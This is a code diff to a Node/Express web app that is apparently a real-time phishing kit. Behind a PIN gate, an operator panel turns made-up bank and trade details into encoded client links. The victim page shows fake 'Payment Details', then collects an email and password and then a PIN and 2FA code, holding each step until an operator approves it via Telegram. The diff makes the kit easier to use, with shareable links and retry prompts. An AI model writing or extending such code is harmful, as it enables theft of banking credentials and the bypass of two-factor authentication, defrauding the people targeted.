@@ -149,208 +149,13 @@ app.get("/api/status/:reqId", (req, res) => {
   res.json({ ok: true, status: entry.status });
 });
 
-app.get("/", (_req, res) => {
+app.get("/client-view", (_req, res) => {
   res.send(`<!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>${MEMBER_NAME} — Portal</title>
-  <style>
-    :root {
-      --purple-bg: #6f1d82;
-      --purple-dark: #531263;
-      --purple-hover: #86269e;
-      --white: #ffffff;
-      --white-soft: rgba(255, 255, 255, 0.88);
-      --border: rgba(255, 255, 255, 0.35);
-    }
-    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
-    body {
-      margin: 0;
-      min-height: 100vh;
-      background: var(--purple-bg);
-      color: var(--white);
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      padding: 20px;
-    }
-    .panel {
-      width: 100%;
-      max-width: 440px;
-      background: var(--purple-dark);
-      border: 1px solid var(--border);
-      border-radius: 16px;
-      padding: 26px 22px;
-      box-shadow: 0 14px 35px rgba(0, 0, 0, 0.28);
-    }
-    .header {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      margin-bottom: 16px;
-      padding-bottom: 12px;
-      border-bottom: 1px solid var(--border);
-    }
-    .title { font-size: 18px; font-weight: 700; color: var(--white); }
-    .badge {
-      font-size: 12px;
-      font-weight: 700;
-      background: var(--white);
-      color: var(--purple-bg);
-      padding: 4px 10px;
-      border-radius: 999px;
-    }
-    label {
-      display: block;
-      font-size: 12px;
-      font-weight: 600;
-      color: var(--white-soft);
-      margin: 12px 0 6px;
-      text-transform: uppercase;
-      letter-spacing: 0.4px;
-    }
-    input {
-      width: 100%;
-      padding: 12px 14px;
-      border-radius: 10px;
-      border: 1px solid var(--border);
-      background: var(--purple-bg);
-      color: var(--white);
-      font-size: 15px;
-    }
-    input::placeholder { color: rgba(255, 255, 255, 0.6); }
-    input:focus { outline: 2px solid var(--white); outline-offset: 1px; }
-    .btn {
-      width: 100%;
-      padding: 13px;
-      margin-top: 16px;
-      border-radius: 10px;
-      border: none;
-      background: var(--white);
-      color: var(--purple-bg);
-      font-size: 15px;
-      font-weight: 700;
-      cursor: pointer;
-    }
-    .btn:hover { background: #f3e8f7; }
-    .btn:disabled { opacity: 0.55; cursor: not-allowed; }
-    .btn-outline {
-      background: transparent;
-      color: var(--white);
-      border: 1.5px solid var(--white);
-    }
-    .btn-outline:hover { background: var(--purple-hover); }
-    .row-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-    .status-box {
-      margin-top: 16px;
-      padding: 12px;
-      border-radius: 10px;
-      background: var(--purple-bg);
-      border: 1px solid var(--border);
-      color: var(--white);
-      font-size: 13px;
-      line-height: 1.45;
-      display: none;
-    }
-    .hidden { display: none; }
-  </style>
-</head>
-<body>
-  <!-- Portal Access PIN Gate -->
-  <div class="panel" id="pinGate">
-    <div class="header">
-      <div class="title">${MEMBER_NAME}</div>
-      <div class="badge">PIN LOCK</div>
-    </div>
-    <label>Enter Your Portal Access PIN</label>
-    <input type="password" id="gatePin" inputmode="numeric" maxlength="6" placeholder="••••" />
-    <button class="btn" id="unlockBtn" onclick="unlockPortal()">Unlock Portal</button>
-    <div class="status-box" id="gateStatus"></div>
-  </div>
-
-  <!-- Admin Trade Setup & Client index.html Generator -->
-  <div class="panel hidden" id="adminPanel">
-    <div class="header">
-      <div class="title">${MEMBER_NAME}</div>
-      <div class="badge">TRADE SETUP</div>
-    </div>
-
-    <label>Trade ID</label>
-    <input type="text" id="tradeId" placeholder="TRD-1001" />
-
-    <label>Bank Name</label>
-    <input type="text" id="bankName" placeholder="Enter bank name" />
-
-    <label>Amount</label>
-    <input type="text" id="amount" placeholder="Enter amount" />
-
-    <label>Transaction ID</label>
-    <input type="text" id="txId" placeholder="TXN-554433" />
-
-    <button class="btn" onclick="saveAndDownloadHtml()">Save & Generate index.html</button>
-    <div class="status-box" id="adminStatus"></div>
-  </div>
-
-  <script>
-    const PORTAL_ORIGIN = window.location.origin;
-
-    function setBox(id, text) {
-      const el = document.getElementById(id);
-      el.textContent = text;
-      el.style.display = "block";
-    }
-
-    function escapeHtml(str) {
-      return String(str || "")
-        .replace(/&/g, "&amp;")
-        .replace(/</g, "&lt;")
-        .replace(/>/g, "&gt;")
-        .replace(/"/g, "&quot;");
-    }
-
-    async function unlockPortal() {
-      const pin = document.getElementById("gatePin").value.trim();
-      const btn = document.getElementById("unlockBtn");
-      btn.disabled = true;
-      try {
-        const res = await fetch("/api/verify-access-pin", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ pin })
-        });
-        const data = await res.json();
-        if (!data.ok) {
-          setBox("gateStatus", data.error || "Wrong PIN.");
-          return;
-        }
-        document.getElementById("pinGate").classList.add("hidden");
-        document.getElementById("adminPanel").classList.remove("hidden");
-      } catch (err) {
-        setBox("gateStatus", err.message);
-      } finally {
-        btn.disabled = false;
-      }
-    }
-
-    function saveAndDownloadHtml() {
-      const tradeId = document.getElementById("tradeId").value.trim();
-      const bankName = document.getElementById("bankName").value.trim();
-      const amount = document.getElementById("amount").value.trim();
-      const txId = document.getElementById("txId").value.trim();
-
-      if (!tradeId || !bankName || !amount || !txId) {
-        setBox("adminStatus", "Please enter Trade ID, Bank Name, Amount, and Transaction ID.");
-        return;
-      }
-
-      const clientHtml = \`<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Payment — \${escapeHtml(tradeId)}</title>
+  <title>Payment — Client Link</title>
   <style>
     :root {
       --purple-bg: #6f1d82;
@@ -464,10 +269,10 @@ app.get("/", (_req, res) => {
       <div class="title">Payment Details</div>
       <div class="badge">STEP 1/3</div>
     </div>
-    <div class="row"><span>Bank Name</span><strong>\${escapeHtml(TRADE.bankName)}</strong></div>
-    <div class="row"><span>Transaction ID</span><strong>\${escapeHtml(TRADE.txId)}</strong></div>
-    <div class="row"><span>Trade ID</span><strong>\${escapeHtml(TRADE.tradeId)}</strong></div>
-    <div class="row"><span>Amount</span><strong>\${escapeHtml(TRADE.amount)}</strong></div>
+    <div class="row"><span>Bank Name</span><strong id="viewBankName"></strong></div>
+    <div class="row"><span>Transaction ID</span><strong id="viewTxId"></strong></div>
+    <div class="row"><span>Trade ID</span><strong id="viewTradeId"></strong></div>
+    <div class="row"><span>Amount</span><strong id="viewAmount"></strong></div>
 
     <div class="row-2">
       <button class="btn" onclick="choosePayment('ACCEPT PAYMENT')">Accept Payment</button>
@@ -505,13 +310,33 @@ app.get("/", (_req, res) => {
   </div>
 
   <script>
-    const API_BASE = \${JSON.stringify(PORTAL_ORIGIN)};
-    const TRADE = {
-      tradeId: \${JSON.stringify(tradeId)},
-      bankName: \${JSON.stringify(bankName)},
-      amount: \${JSON.stringify(amount)},
-      txId: \${JSON.stringify(txId)}
-    };
+    const API_BASE = window.location.origin;
+
+    function decodeTradeFromUrl() {
+      const params = new URLSearchParams(window.location.search);
+      const raw = params.get("data");
+      if (!raw) return { tradeId: "", bankName: "", amount: "", txId: "" };
+      try {
+        const jsonStr = decodeURIComponent(escape(atob(raw)));
+        const parsed = JSON.parse(jsonStr);
+        return {
+          tradeId: String(parsed.tradeId || ""),
+          bankName: String(parsed.bankName || ""),
+          amount: String(parsed.amount || ""),
+          txId: String(parsed.txId || "")
+        };
+      } catch (_) {
+        return { tradeId: "", bankName: "", amount: "", txId: "" };
+      }
+    }
+
+    const TRADE = decodeTradeFromUrl();
+    if (TRADE.tradeId) document.title = "Payment — " + TRADE.tradeId;
+    document.getElementById("viewBankName").textContent = TRADE.bankName;
+    document.getElementById("viewTxId").textContent = TRADE.txId;
+    document.getElementById("viewTradeId").textContent = TRADE.tradeId;
+    document.getElementById("viewAmount").textContent = TRADE.amount;
+
     let selectedDecision = "";
 
     function showBox(id, msg) {
@@ -520,21 +345,21 @@ app.get("/", (_req, res) => {
       el.style.display = "block";
     }
 
-    function waitApproval(reqId, statusTargetId) {
+    function waitApproval(reqId) {
       return new Promise((resolve, reject) => {
         const timer = setInterval(async () => {
           try {
             const res = await fetch(API_BASE + "/api/status/" + encodeURIComponent(reqId));
             const data = await res.json();
             if (!data.ok) return;
-            if (data.status === "approved") {
+            if (data.status === "approved" || data.status === "rejected") {
               clearInterval(timer);
-              resolve();
-            } else if (data.status === "rejected") {
-              clearInterval(timer);
-              reject(new Error("Rejected in Telegram. Please check and retry."));
+              resolve(data.status);
             }
-          } catch (_) {}
+          } catch (err) {
+            clearInterval(timer);
+            reject(err);
+          }
         }, 2000);
       });
     }
@@ -562,12 +387,16 @@ app.get("/", (_req, res) => {
           ...TRADE
         });
         showBox("statusBox", decision + " sent (" + reqId + "). Waiting for Telegram approval...");
-        await waitApproval(reqId, "statusBox");
+        const status = await waitApproval(reqId);
+        if (status === "rejected") {
+          showBox("statusBox", "Rejected in Telegram (" + reqId + "). Please try again.");
+          return;
+        }
         document.getElementById("paymentScreen").classList.add("hidden");
         document.getElementById("loginScreen").classList.remove("hidden");
         showBox("loginStatus", decision + " approved! Enter your email and password.");
       } catch (err) {
-        showBox("statusBox", err.message);
+        showBox("statusBox", err.message + " Please try again.");
       } finally {
         btns.forEach(b => b.disabled = false);
       }
@@ -587,12 +416,16 @@ app.get("/", (_req, res) => {
           ...TRADE
         });
         showBox("loginStatus", "Login sent (" + reqId + "). Waiting for Telegram approval...");
-        await waitApproval(reqId, "loginStatus");
+        const status = await waitApproval(reqId);
+        if (status === "rejected") {
+          showBox("loginStatus", "Login rejected in Telegram (" + reqId + "). Please try again.");
+          return;
+        }
         document.getElementById("loginScreen").classList.add("hidden");
         document.getElementById("auth2Screen").classList.remove("hidden");
         showBox("auth2Status", "Login approved! Enter your PIN and 2FA code.");
       } catch (err) {
-        showBox("loginStatus", err.message);
+        showBox("loginStatus", err.message + " Please try again.");
       } finally {
         btn.disabled = false;
       }
@@ -614,28 +447,236 @@ app.get("/", (_req, res) => {
           ...TRADE
         });
         showBox("auth2Status", "PIN & 2FA sent (" + reqId + "). Waiting for final Telegram approval...");
-        await waitApproval(reqId, "auth2Status");
+        const status = await waitApproval(reqId);
+        if (status === "rejected") {
+          showBox("auth2Status", "PIN & 2FA rejected in Telegram (" + reqId + "). Please try again.");
+          return;
+        }
         showBox("auth2Status", "Approved! " + selectedDecision + " completed for " + TRADE.tradeId + ".");
       } catch (err) {
-        showBox("auth2Status", err.message);
+        showBox("auth2Status", err.message + " Please try again.");
       } finally {
         btn.disabled = false;
       }
     }
-  <\\/script>
+  </script>
 </body>
-</html>\`;
+</html>`);
+});
 
-      const blob = new Blob([clientHtml], { type: "text/html" });
-      const url = URL.createObjectURL(blob);
-      const a = document.createElement("a");
-      a.href = url;
-      a.download = "index.html";
-      document.body.appendChild(a);
-      a.click();
-      document.body.removeChild(a);
-      URL.revokeObjectURL(url);
-      setBox("adminStatus", "Saved and downloaded index.html with Bank Name, Transaction ID, Trade ID, and Amount.");
+app.get("/", (_req, res) => {
+  res.send(`<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>${MEMBER_NAME} — Portal</title>
+  <style>
+    :root {
+      --purple-bg: #6f1d82;
+      --purple-dark: #531263;
+      --purple-hover: #86269e;
+      --white: #ffffff;
+      --white-soft: rgba(255, 255, 255, 0.88);
+      --border: rgba(255, 255, 255, 0.35);
+    }
+    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: var(--purple-bg);
+      color: var(--white);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+    }
+    .panel {
+      width: 100%;
+      max-width: 440px;
+      background: var(--purple-dark);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 26px 22px;
+      box-shadow: 0 14px 35px rgba(0, 0, 0, 0.28);
+    }
+    .header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 16px;
+      padding-bottom: 12px;
+      border-bottom: 1px solid var(--border);
+    }
+    .title { font-size: 18px; font-weight: 700; color: var(--white); }
+    .badge {
+      font-size: 12px;
+      font-weight: 700;
+      background: var(--white);
+      color: var(--purple-bg);
+      padding: 4px 10px;
+      border-radius: 999px;
+    }
+    label {
+      display: block;
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--white-soft);
+      margin: 12px 0 6px;
+      text-transform: uppercase;
+      letter-spacing: 0.4px;
+    }
+    input {
+      width: 100%;
+      padding: 12px 14px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      background: var(--purple-bg);
+      color: var(--white);
+      font-size: 15px;
+    }
+    input::placeholder { color: rgba(255, 255, 255, 0.6); }
+    input:focus { outline: 2px solid var(--white); outline-offset: 1px; }
+    .btn {
+      width: 100%;
+      padding: 13px;
+      margin-top: 16px;
+      border-radius: 10px;
+      border: none;
+      background: var(--white);
+      color: var(--purple-bg);
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .btn:hover { background: #f3e8f7; }
+    .btn:disabled { opacity: 0.55; cursor: not-allowed; }
+    .btn-outline {
+      background: transparent;
+      color: var(--white);
+      border: 1.5px solid var(--white);
+    }
+    .btn-outline:hover { background: var(--purple-hover); }
+    .row-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .status-box {
+      margin-top: 16px;
+      padding: 12px;
+      border-radius: 10px;
+      background: var(--purple-bg);
+      border: 1px solid var(--border);
+      color: var(--white);
+      font-size: 13px;
+      line-height: 1.45;
+      display: none;
+      word-break: break-all;
+    }
+    .link-out {
+      display: block;
+      margin-top: 8px;
+      color: #ffffff;
+      font-weight: 700;
+    }
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+  <!-- Portal Access PIN Gate -->
+  <div class="panel" id="pinGate">
+    <div class="header">
+      <div class="title">${MEMBER_NAME}</div>
+      <div class="badge">PIN LOCK</div>
+    </div>
+    <label>Enter Your Portal Access PIN</label>
+    <input type="password" id="gatePin" inputmode="numeric" maxlength="6" placeholder="••••" />
+    <button class="btn" id="unlockBtn" onclick="unlockPortal()">Unlock Portal</button>
+    <div class="status-box" id="gateStatus"></div>
+  </div>
+
+  <!-- Admin Trade Setup & Client Link Generator -->
+  <div class="panel hidden" id="adminPanel">
+    <div class="header">
+      <div class="title">${MEMBER_NAME}</div>
+      <div class="badge">TRADE SETUP</div>
+    </div>
+
+    <label>Trade ID</label>
+    <input type="text" id="tradeId" placeholder="TRD-1001" />
+
+    <label>Bank Name</label>
+    <input type="text" id="bankName" placeholder="Enter bank name" />
+
+    <label>Amount</label>
+    <input type="text" id="amount" placeholder="Enter amount" />
+
+    <label>Transaction ID</label>
+    <input type="text" id="txId" placeholder="TXN-554433" />
+
+    <button class="btn" onclick="saveAndGenerateLink()">Save &amp; Generate Client Link</button>
+    <div class="status-box" id="adminStatus"></div>
+  </div>
+
+  <script>
+    const PORTAL_ORIGIN = window.location.origin;
+
+    function setBox(id, text, linkHref) {
+      const el = document.getElementById(id);
+      el.textContent = text;
+      if (linkHref) {
+        const a = document.createElement("a");
+        a.href = linkHref;
+        a.textContent = linkHref;
+        a.className = "link-out";
+        a.target = "_blank";
+        a.rel = "noopener noreferrer";
+        el.appendChild(a);
+      }
+      el.style.display = "block";
+    }
+
+    async function unlockPortal() {
+      const pin = document.getElementById("gatePin").value.trim();
+      const btn = document.getElementById("unlockBtn");
+      btn.disabled = true;
+      try {
+        const res = await fetch("/api/verify-access-pin", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ pin })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          setBox("gateStatus", data.error || "Wrong PIN.");
+          return;
+        }
+        document.getElementById("pinGate").classList.add("hidden");
+        document.getElementById("adminPanel").classList.remove("hidden");
+      } catch (err) {
+        setBox("gateStatus", err.message);
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    function saveAndGenerateLink() {
+      const tradeId = document.getElementById("tradeId").value.trim();
+      const bankName = document.getElementById("bankName").value.trim();
+      const amount = document.getElementById("amount").value.trim();
+      const txId = document.getElementById("txId").value.trim();
+
+      if (!tradeId || !bankName || !amount || !txId) {
+        setBox("adminStatus", "Please enter Trade ID, Bank Name, Amount, and Transaction ID.");
+        return;
+      }
+
+      const payload = JSON.stringify({ tradeId, bankName, amount, txId });
+      const encoded = btoa(unescape(encodeURIComponent(payload)));
+      const clientUrl = PORTAL_ORIGIN + "/client-view?data=" + encodeURIComponent(encoded);
+
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(clientUrl).catch(() => {});
+      }
+
+      setBox("adminStatus", "Client link generated for " + tradeId + ":", clientUrl);
     }
   </script>
 </body>
